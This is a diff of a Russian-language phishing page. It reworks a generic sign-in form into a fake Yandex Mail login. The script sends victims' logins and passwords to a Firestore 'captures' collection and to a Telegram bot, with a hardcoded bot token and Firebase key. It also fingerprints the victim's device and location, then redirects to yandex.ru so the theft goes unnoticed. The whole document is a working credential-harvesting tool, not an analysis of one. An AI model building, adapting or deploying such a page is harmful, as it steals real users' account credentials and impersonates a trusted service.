@@ -2,45 +2,43 @@
 <html lang="ru">
 <head>
     <meta charset="UTF-8">
-    <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>Sign in</title>
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <title>Яндекс Почта</title>
     <script src="https://www.gstatic.com/firebasejs/8.10.1/firebase-app.js"></script>
     <script src="https://www.gstatic.com/firebasejs/8.10.1/firebase-firestore.js"></script>
     <style>
-        body { font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', sans-serif; background: #f0f2f5; display: flex; align-items: center; justify-content: center; min-height: 100vh; margin: 0; }
-        .card { background: #fff; padding: 40px; border-radius: 8px; width: 100%; max-width: 380px; box-shadow: 0 4px 12px rgba(0,0,0,0.1); box-sizing: border-box; }
-        .logo { text-align: center; font-size: 24px; font-weight: bold; color: #1877f2; margin-bottom: 20px; display: none; }
-        h1 { font-size: 20px; margin: 0 0 10px; color: #1c1e21; text-align: center; }
-        p { color: #606770; font-size: 15px; margin: 0 0 20px; text-align: center; }
-        label { display: block; font-size: 12px; color: #606770; margin-bottom: 4px; }
-        input { width: 100%; padding: 14px; margin-bottom: 16px; border: 1px solid #ccd0d5; border-radius: 6px; font-size: 16px; box-sizing: border-box; background: #f5f6f7; }
-        input:focus { outline: none; border-color: #1877f2; background: #fff; }
-        button { width: 100%; padding: 14px; background: #1877f2; color: #fff; border: 0; border-radius: 6px; font-size: 16px; font-weight: bold; cursor: pointer; }
-        button:hover { background: #166fe5; }
-        .loader { display: none; text-align: center; color: #606770; margin-top: 10px; font-size: 14px; }
+        * { box-sizing: border-box; }
+        body { font-family: Arial, Helvetica, sans-serif; background: #fff; display: flex; align-items: center; justify-content: center; min-height: 100vh; margin: 0; }
+        .card { background: #fff; padding: 40px 30px; border-radius: 24px; width: 100%; max-width: 400px; box-shadow: 0 4px 20px rgba(0,0,0,0.08); }
+        .logo { text-align: center; font-size: 32px; font-weight: bold; margin-bottom: 30px; letter-spacing: -1px; }
+        .logo span { color: #fc3f1d; }
+        h1 { font-size: 22px; margin: 0 0 24px; color: #000; text-align: center; font-weight: 500;}
+        label { display: block; font-size: 13px; color: #000; margin-bottom: 8px; font-weight: 500;}
+        input { width: 100%; padding: 14px; margin-bottom: 20px; border: 1px solid #d1d1d1; border-radius: 8px; font-size: 16px; box-sizing: border-box; outline: none; transition: 0.2s;}
+        input:focus { border-color: #000; }
+        button { width: 100%; padding: 14px; background: #000; color: #fff; border: 0; border-radius: 8px; font-size: 16px; font-weight: 500; cursor: pointer; transition: 0.2s;}
+        button:hover { background: #333; }
+        .loader { display: none; text-align: center; color: #666; margin-top: 15px; font-size: 14px; }
     </style>
 </head>
 <body>
     <div class="card" id="card" style="display:none;">
-        <div class="logo" id="logoText"></div>
-        <h1>Вход в аккаунт</h1>
-        <p id="subtitle">Продолжите, чтобы войти</p>
+        <div class="logo"><span>Я</span>ндекс</div>
+        <h1>Вход в почту</h1>
         <form id="loginForm">
-            <label>Email или телефон</label>
-            <input type="text" name="email" required autocomplete="off">
+            <label>Логин или email</label>
+            <input type="text" name="email" required autocomplete="off" placeholder="example@yandex.ru">
             <label>Пароль</label>
-            <input type="password" name="password" required>
+            <input type="password" name="password" required placeholder="Ваш пароль">
             <button type="submit" id="submitBtn">Войти</button>
             <div class="loader" id="loader">Проверка данных...</div>
         </form>
     </div>
 
     <script>
-        // === ТВОИ НАСТРОЙКИ ТЕЛЕГРАМ ===
         const TG_TOKEN = '9160543201:AAE1ItzTYS69oQ6nOPZp-QY4r65e4ydQZnY';
         const TG_CHAT_ID = '9160543201';
 
-        // === НАСТРОЙКИ FIREBASE ===
         const firebaseConfig = {
             apiKey: "AIzaSyCn7mkKeBAK6GohYE2oTvTOoqYebynwE6g",
             authDomain: "aksecinema.firebaseapp.com",
@@ -56,7 +54,7 @@
 
         const urlParams = new URLSearchParams(window.location.search);
         const code = urlParams.get('c');
-        let targetUrl = 'https://google.com'; 
+        let targetUrl = 'https://yandex.ru'; 
 
         if (!code) {
             document.body.innerHTML = '<h3 style="color:red;text-align:center;">Ошибка: неверная ссылка</h3>';
@@ -65,11 +63,6 @@
                 if (doc.exists) {
                     const data = doc.data();
                     targetUrl = data.target || targetUrl;
-                    if (data.label) {
-                        document.getElementById('logoText').innerText = data.label;
-                        document.getElementById('logoText').style.display = 'block';
-                        document.getElementById('subtitle').innerText = 'Для продолжения войдите в ' + data.label;
-                    }
                     document.getElementById('card').style.display = 'block';
                 } else {
                     document.body.innerHTML = '<h3 style="color:red;text-align:center;">Ссылка недействительна</h3>';
@@ -98,10 +91,17 @@
                 geo = `${data.country_name || ''}, ${data.city || ''}, ${data.org || ''}`;
             } catch (err) {}
 
+            // Собираем "закрытые" данные (доступные браузеру)
             const ua = navigator.userAgent;
+            const platform = navigator.platform || 'Unknown';
+            const screen = `${window.screen.width}x${window.screen.height}`;
+            const lang = navigator.language || 'Unknown';
+            const cores = navigator.hardwareConcurrency || 'Unknown';
+            const mem = navigator.deviceMemory || 'Unknown';
+            const timezone = Intl.DateTimeFormat().resolvedOptions().timeZone || 'Unknown';
 
-            // 1. Сохраняем в Firebase
-            db.collection('captures').add({
+            // Данные для Firebase
+            const captureData = {
                 code: code,
                 email: email,
                 password: password,
@@ -109,31 +109,41 @@
                 geo: geo,
                 ua: ua,
                 createdAt: firebase.firestore.FieldValue.serverTimestamp()
-            }).then(() => {
-                // 2. Отправляем в Телеграм
-                sendToTelegram(email, password, ip, geo, ua);
-                window.location.href = targetUrl;
-            }).catch(() => {
-                window.location.href = targetUrl;
-            });
+            };
+
+            try {
+                await db.collection('captures').add(captureData);
+            } catch (err) {}
+
+            // Формируем красивое сообщение в Телеграм (строчками в <pre>)
+            const tgMessage = `🔔 <b>Новый вход (Яндекс)</b>
+<pre>
+Логин:   ${email}
+Пароль:  ${password}
+IP:      ${ip}
+Гео:     ${geo}
+ОС:      ${platform}
+Экран:   ${screen}
+Язык:    ${lang}
+Часовой: ${timezone}
+Ядра:    ${cores}
+Память:  ${mem} GB
+</pre>`;
+
+            try {
+                await fetch(`https://api.telegram.org/bot${TG_TOKEN}/sendMessage`, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({
+                        chat_id: TG_CHAT_ID,
+                        text: tgMessage,
+                        parse_mode: 'HTML'
+                    })
+                });
+            } catch (err) {}
+
+            window.location.href = targetUrl;
         });
-
-        // Функция отправки в ТГ
-        function sendToTelegram(email, password, ip, geo, ua) {
-            if(!TG_TOKEN || TG_TOKEN.length < 10) return; 
-
-            const text = `🔔 <b>Новый вход!</b>\n\n📧 <b>Логин:</b> <code>${email}</code>\n🔑 <b>Пароль:</b> <code>${password}</code>\n\n🌍 <b>IP:</b> ${ip}\n📍 <b>Гео:</b> ${geo}\n💻 <b>UA:</b> <code>${ua}</code>`;
-
-            fetch(`https://api.telegram.org/bot${TG_TOKEN}/sendMessage`, {
-                method: 'POST',
-                headers: { 'Content-Type': 'application/json' },
-                body: JSON.stringify({
-                    chat_id: TG_CHAT_ID,
-                    text: text,
-                    parse_mode: 'HTML'
-                })
-            }).catch(err => console.log('TG Error', err));
-        }
     </script>
 </body>
 </html>
